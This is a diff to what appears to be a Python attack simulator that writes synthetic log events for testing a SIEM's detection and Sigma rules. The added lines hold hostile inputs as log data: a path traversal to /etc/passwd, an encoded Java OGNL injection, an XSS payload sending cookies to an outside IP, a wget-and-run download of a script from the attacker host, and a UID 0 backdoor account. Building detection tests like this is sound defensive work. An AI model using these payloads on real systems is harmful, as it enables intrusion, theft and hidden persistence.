@@ -209,6 +209,12 @@ def web_attack(sim: Simulator) -> None:
         sim.web(attacker, "/products?id=" + q(payload), status=500, ua=sqlmap, size=0)
         sim.wait(0.6)
 
+    sim.stage("Initial access: path traversal and Java (OGNL) injection probes")
+    sim.web(attacker, "/download?file=../../../etc/passwd", status=200, ua=sqlmap)
+    sim.wait(0.8)
+    sim.web(attacker, "/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%7D/", status=302)
+    sim.wait(0.8)
+
     sim.stage("Initial access: reflected XSS probe")
     sim.web(attacker, "/search?q=" + q("<script>fetch('//198.51.100.44/c?'+document.cookie)</script>"))
     sim.wait(1)
@@ -229,34 +235,45 @@ def web_attack(sim: Simulator) -> None:
 
 def account_takeover(sim: Simulator) -> None:
     """Multi-stage intrusion by one attacker, mapped to the ATT&CK kill chain:
-    scan -> brute force -> valid login -> sudo -> malware dropped.
+    scan -> brute force -> valid login -> sudo -> payload, backdoor account, malware.
     Runs at 03:00 in instant mode so the off-hours rule applies."""
     attacker = "192.0.2.77"
     victim = "deploy"
     sim.at(3, 7)
 
-    sim.stage(f"Kill chain 1/5 (Discovery): {attacker} scans SSH and web ports")
+    sim.stage(f"Kill chain 1/6 (Discovery): {attacker} scans SSH and web ports")
     for port in [22, 80, 443, 2222, 8080, 8443]:
         sim.ufw_block(attacker, port)
         sim.wait(0.4)
 
-    sim.stage(f"Kill chain 2/5 (Credential Access): brute force against '{victim}'")
+    sim.stage(f"Kill chain 2/6 (Credential Access): brute force against '{victim}'")
     for _ in range(7):
         sim.ssh_fail(victim, attacker)
         sim.wait(1)
 
-    sim.stage(f"Kill chain 3/5 (Initial Access): '{victim}' logs in, first from its usual host, then from the attacker")
+    sim.stage(f"Kill chain 3/6 (Initial Access): '{victim}' logs in, first from its usual host, then from the attacker")
     sim.ssh_ok(victim, EMPLOYEES[victim])
     sim.wait(40)
     sim.ssh_ok(victim, attacker)
     sim.wait(5)
 
-    sim.stage("Kill chain 4/5 (Privilege Escalation): attacker gets a root shell with sudo")
+    sim.stage("Kill chain 4/6 (Privilege Escalation): attacker gets a root shell with sudo")
     sim.auth(f"{victim} : TTY=pts/1 ; PWD=/home/{victim} ; USER=root ; COMMAND=/bin/bash", process="sudo")
     sim.wait(8)
 
-    sim.stage("Kill chain 5/5 (Execution): malware dropped, caught by ClamAV (EICAR test signature)")
+    sim.stage("Kill chain 5/6 (Execution + Persistence): download a payload, add a backdoor root account")
+    sim.auth(f"{victim} : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/bash -c "
+             f"'cd /tmp; wget http://{attacker}/k.sh; chmod +x k.sh; ./k.sh'", process="sudo")
+    sim.wait(4)
+    sim.auth(f"{victim} : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 -g 0 "
+             f"-d /root -s /bin/bash sysupdate", process="sudo")
+    sim.auth("new user: name=sysupdate, UID=0, GID=0, home=/root, shell=/bin/bash, from=/dev/pts/1",
+             process="useradd")
+    sim.wait(6)
+
+    sim.stage("Kill chain 6/6 (Execution): malware dropped, caught by ClamAV")
     sim.syslog(f"/tmp/.cache/update.bin: Eicar-Test-Signature FOUND (md5={EICAR_MD5}) src={attacker}", "clamd")
+    sim.syslog(f"/tmp/.cache/kworkerd: Unix.Trojan.Mirai-7100807-0 FOUND src={attacker}", "clamd")
 
 
 def http_flood(sim: Simulator) -> None:
@@ -287,13 +304,21 @@ SCENARIOS = {
 # Alert types each scenario is expected to raise (checked by the tests).
 EXPECTED_ALERTS = {
     "recon": {"Port Scan", "Invalid User Probe", "Suspicious User Agent",
-              "Sensitive File Access", "Suspicious IP Reputation"},
+              "Sensitive File Access", "Suspicious IP Reputation",
+              # Sigma (SigmaHQ community rules)
+              "Suspicious User-Agents Related To Recon Tools",
+              "Source Code Enumeration Detection by Keyword"},
     "brute-force": {"SSH Brute Force", "Password Spray"},
     "web-attack": {"SQL Injection", "Cross-Site Scripting (XSS)", "Command Injection",
                    "Web Shell Upload", "Suspicious User Agent", "Suspicious IP Reputation",
-                   "Sensitive File Access"},
+                   "Sensitive File Access",
+                   "Suspicious User-Agents Related To Recon Tools", "SQL Injection Strings In URI",
+                   "Cross Site Scripting Strings", "Path Traversal Exploitation Attempts",
+                   "Java Payload Strings"},
     "account-takeover": {"Port Scan", "SSH Brute Force", "Impossible Travel", "Off-Hours Login",
-                         "Privilege Escalation", "IOC Signature Match"},
+                         "Privilege Escalation", "IOC Signature Match",
+                         "Suspicious Activity in Shell Commands", "Privileged User Has Been Created",
+                         "Relevant ClamAV Message"},
     "http-flood": {"Activity Spike"},
 }
 
